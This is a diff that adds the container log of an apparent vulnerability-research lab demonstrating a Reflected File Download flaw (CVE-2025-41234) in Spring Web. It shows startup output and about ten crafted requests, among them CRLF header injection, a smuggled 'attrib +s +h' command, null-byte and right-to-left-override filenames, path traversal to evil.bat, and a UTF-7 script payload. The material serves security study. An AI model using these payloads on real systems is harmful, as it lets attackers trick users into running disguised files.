@@ -1,0 +1,124 @@
+=== FORGE Vulnerability Research Framework ===
+CVE ID: CVE-2025-41234
+Package: org.springframework:spring-web 6.1.10
+Vulnerability: Reflected File Download (RFD)
+Application Type: Spring Boot Web Application
+HTTP Endpoints: Accessible on port 8080
+WARNING: This container demonstrates vulnerabilities!
+=========================================
+
+🔍 Container Startup Diagnostics:
+Java version:
+Picked up JAVA_TOOL_OPTIONS: -Djava.security.egd=file:/dev/./urandom -Djava.awt.headless=true
+openjdk version "17.0.16" 2025-07-15
+OpenJDK Runtime Environment Temurin-17.0.16+8 (build 17.0.16+8)
+OpenJDK 64-Bit Server VM Temurin-17.0.16+8 (build 17.0.16+8, mixed mode, sharing)
+
+JAR file info:
+-rw-r--r-- 1 vulnapp vulnapp 23M Nov  7 21:59 /app/app.jar
+
+JVM Options: -Xmx512m -Xms256m -XX:+HeapDumpOnOutOfMemoryError -XX:HeapDumpPath=/app/oom_dump.hprof -XX:+UseG1GC -XX:MaxGCPauseMillis=200
+
+📦 Starting Spring Boot web application on port 8080...
+Endpoints:
+  - Health: http://localhost:8080/
+  - Vulnerable (GET): http://localhost:8080/vulnerable?filename=FILE&charset=CHARSET
+  - Vulnerable (POST): http://localhost:8080/vulnerable
+
+⚠️  If container exits immediately, check logs above for errors
+
+Picked up JAVA_TOOL_OPTIONS: -Djava.security.egd=file:/dev/./urandom -Djava.awt.headless=true
+
+  .   ____          _            __ _ _
+ /\\ / ___'_ __ _ _(_)_ __  __ _ \ \ \ \
+( ( )\___ | '_ | '_| | '_ \/ _` | \ \ \ \
+ \\/  ___)| |_)| | | | | || (_| |  ) ) ) )
+  '  |____| .__|_| |_|_| |_\__, | / / / /
+ =========|_|==============|___/=/_/_/_/
+ :: Spring Boot ::                (v3.2.5)
+
+2025-11-07 22:00:11 - Starting VulnApplication v1.0-SNAPSHOT using Java 17.0.16 with PID 1 (/app/app.jar started by vulnapp in /app)
+2025-11-07 22:00:11 - Running with Spring Boot v3.2.5, Spring v6.1.6
+2025-11-07 22:00:11 - No active profile set, falling back to 1 default profile: "default"
+2025-11-07 22:00:12 - Tomcat initialized with port 8080 (http)
+2025-11-07 22:00:12 - Starting service [Tomcat]
+2025-11-07 22:00:12 - Starting Servlet engine: [Apache Tomcat/10.1.20]
+2025-11-07 22:00:12 - Initializing Spring embedded WebApplicationContext
+2025-11-07 22:00:12 - Root WebApplicationContext: initialization completed in 468 ms
+2025-11-07 22:00:12 - Filter 'webMvcObservationFilter' configured for use
+2025-11-07 22:00:12 - 7 mappings in 'requestMappingHandlerMapping'
+2025-11-07 22:00:12 - Patterns [/webjars/**, /**] in 'resourceHandlerMapping'
+2025-11-07 22:00:12 - ControllerAdvice beans: 0 @ModelAttribute, 0 @InitBinder, 1 RequestBodyAdvice, 1 ResponseBodyAdvice
+2025-11-07 22:00:12 - ControllerAdvice beans: 0 @ExceptionHandler, 1 ResponseBodyAdvice
+2025-11-07 22:00:12 - Exposing 3 endpoint(s) beneath base path '/actuator'
+2025-11-07 22:00:12 - Tomcat started on port 8080 (http) with context path ''
+2025-11-07 22:00:12 - Started VulnApplication in 0.919 seconds (process running for 1.113)
+2025-11-07 22:00:48 - Initializing Spring DispatcherServlet 'dispatcherServlet'
+2025-11-07 22:00:48 - Initializing Servlet 'dispatcherServlet'
+2025-11-07 22:00:48 - Detected StandardServletMultipartResolver
+2025-11-07 22:00:48 - Detected AcceptHeaderLocaleResolver
+2025-11-07 22:00:48 - Detected FixedThemeResolver
+2025-11-07 22:00:48 - Detected org.springframework.web.servlet.view.DefaultRequestToViewNameTranslator@28063862
+2025-11-07 22:00:48 - Detected org.springframework.web.servlet.support.SessionFlashMapManager@38157842
+2025-11-07 22:00:48 - enableLoggingRequestDetails='false': request parameters and headers will be masked to prevent unsafe logging of potentially sensitive data
+2025-11-07 22:00:48 - Completed initialization in 2 ms
+2025-11-07 22:00:48 - GET "/", parameters={}
+2025-11-07 22:00:48 - Mapped to com.vuln.VulnerableController#health()
+2025-11-07 22:00:48 - Using 'application/json', given [*/*] and supported [application/json, application/*+json]
+2025-11-07 22:00:48 - Writing [{cve=CVE-2025-41234, application=Spring Web RFD Vulnerability Demo, version=6.1.10, status=UP}]
+2025-11-07 22:00:48 - Completed 200 OK
+2025-11-07 22:05:03 - GET "/api/health", parameters={}
+2025-11-07 22:05:03 - Mapped to com.vuln.VulnerableController#apiHealth()
+2025-11-07 22:05:03 - Using 'application/json', given [*/*] and supported [application/json, application/*+json]
+2025-11-07 22:05:03 - Writing [{cve=CVE-2025-41234, application=Spring Web RFD Vulnerability Demo, version=6.1.10, status=UP}]
+2025-11-07 22:05:03 - Completed 200 OK
+2025-11-07 22:05:03 - GET "/vulnerable?filename=test.txt%0D%0AContent-Type%3A+text%2Fhtml%0D%0A%0D%0A%3Chtml%3E%3Cbody%3EXSS%3C%2Fbody%3E%3C%2Fhtml%3E&charset=UTF-8&content=Test+content+for+RFD+vulnerability+demonstration", parameters={masked}
+2025-11-07 22:05:03 - Mapped to com.vuln.VulnerableController#downloadFile(String, String, String)
+2025-11-07 22:05:03 - Found 'Content-Type:text/plain' in response
+2025-11-07 22:05:03 - Writing [Byte array resource [resource loaded from byte array]]
+2025-11-07 22:05:03 - Completed 200 OK
+2025-11-07 22:05:04 - GET "/vulnerable?filename=test.bat%22%3B+attrib+%2Bs+%2Bh&charset=UTF-8&content=Test+content+for+RFD+vulnerability+demonstration", parameters={masked}
+2025-11-07 22:05:04 - Mapped to com.vuln.VulnerableController#downloadFile(String, String, String)
+2025-11-07 22:05:04 - Found 'Content-Type:text/plain' in response
+2025-11-07 22:05:04 - Writing [Byte array resource [resource loaded from byte array]]
+2025-11-07 22:05:04 - Completed 200 OK
+2025-11-07 22:05:04 - GET "/vulnerable?filename=test%00null.bat&charset=ISO-8859-1&content=Test+content+for+RFD+vulnerability+demonstration", parameters={masked}
+2025-11-07 22:05:04 - Mapped to com.vuln.VulnerableController#downloadFile(String, String, String)
+2025-11-07 22:05:04 - Found 'Content-Type:text/plain' in response
+2025-11-07 22:05:04 - Writing [Byte array resource [resource loaded from byte array]]
+2025-11-07 22:05:04 - Completed 200 OK
+2025-11-07 22:05:05 - GET "/vulnerable?filename=malicious%C2%80%C2%81.exe&charset=Windows-1252&content=Test+content+for+RFD+vulnerability+demonstration", parameters={masked}
+2025-11-07 22:05:05 - Mapped to com.vuln.VulnerableController#downloadFile(String, String, String)
+2025-11-07 22:05:05 - Using 'application/json', given [*/*] and supported [*/*, application/json, application/*+json]
+2025-11-07 22:05:05 - Writing [Byte array resource [resource loaded from byte array]]
+2025-11-07 22:05:05 - Completed 500 INTERNAL_SERVER_ERROR
+2025-11-07 22:05:05 - GET "/vulnerable?filename=..%2F..%2Fevil.bat&charset=UTF-8&content=Test+content+for+RFD+vulnerability+demonstration", parameters={masked}
+2025-11-07 22:05:05 - Mapped to com.vuln.VulnerableController#downloadFile(String, String, String)
+2025-11-07 22:05:05 - Found 'Content-Type:text/plain' in response
+2025-11-07 22:05:05 - Writing [Byte array resource [resource loaded from byte array]]
+2025-11-07 22:05:05 - Completed 200 OK
+2025-11-07 22:05:06 - GET "/vulnerable?filename=document.txt.bat&charset=UTF-8&content=Test+content+for+RFD+vulnerability+demonstration", parameters={masked}
+2025-11-07 22:05:06 - Mapped to com.vuln.VulnerableController#downloadFile(String, String, String)
+2025-11-07 22:05:06 - Found 'Content-Type:text/plain' in response
+2025-11-07 22:05:06 - Writing [Byte array resource [resource loaded from byte array]]
+2025-11-07 22:05:06 - Completed 200 OK
+2025-11-07 22:05:06 - GET "/vulnerable?filename=%2BADw-script%2BAD4-alert%281%29%2BADw-%2Fscript%2BAD4-.txt&charset=UTF-7&content=Test+content+for+RFD+vulnerability+demonstration", parameters={masked}
+2025-11-07 22:05:06 - Mapped to com.vuln.VulnerableController#downloadFile(String, String, String)
+2025-11-07 22:05:06 - Found 'Content-Type:text/plain' in response
+2025-11-07 22:05:06 - Writing [Byte array resource [resource loaded from byte array]]
+2025-11-07 22:05:06 - Completed 200 OK
+2025-11-07 22:05:07 - GET "/vulnerable?filename=file%22.bat%22+%22&charset=UTF-8&content=Test+content+for+RFD+vulnerability+demonstration", parameters={masked}
+2025-11-07 22:05:07 - Mapped to com.vuln.VulnerableController#downloadFile(String, String, String)
+2025-11-07 22:05:07 - Found 'Content-Type:text/plain' in response
+2025-11-07 22:05:07 - Writing [Byte array resource [resource loaded from byte array]]
+2025-11-07 22:05:07 - Completed 200 OK
+2025-11-07 22:05:07 - GET "/vulnerable?filename=test%E2%80%AE.bat.txt&charset=UTF-8&content=Test+content+for+RFD+vulnerability+demonstration", parameters={masked}
+2025-11-07 22:05:07 - Mapped to com.vuln.VulnerableController#downloadFile(String, String, String)
+2025-11-07 22:05:08 - Found 'Content-Type:text/plain' in response
+2025-11-07 22:05:08 - Writing [Byte array resource [resource loaded from byte array]]
+2025-11-07 22:05:08 - Completed 200 OK
+2025-11-07 22:05:08 - GET "/vulnerable?filename=test.txt%0D%0A+Content-Type%3A+application%2Foctet-stream&charset=UTF-8&content=Test+content+for+RFD+vulnerability+demonstration", parameters={masked}
+2025-11-07 22:05:08 - Mapped to com.vuln.VulnerableController#downloadFile(String, String, String)
+2025-11-07 22:05:08 - Found 'Content-Type:text/plain' in response
+2025-11-07 22:05:08 - Writing [Byte array resource [resource loaded from byte array]]
+2025-11-07 22:05:08 - Completed 200 OK
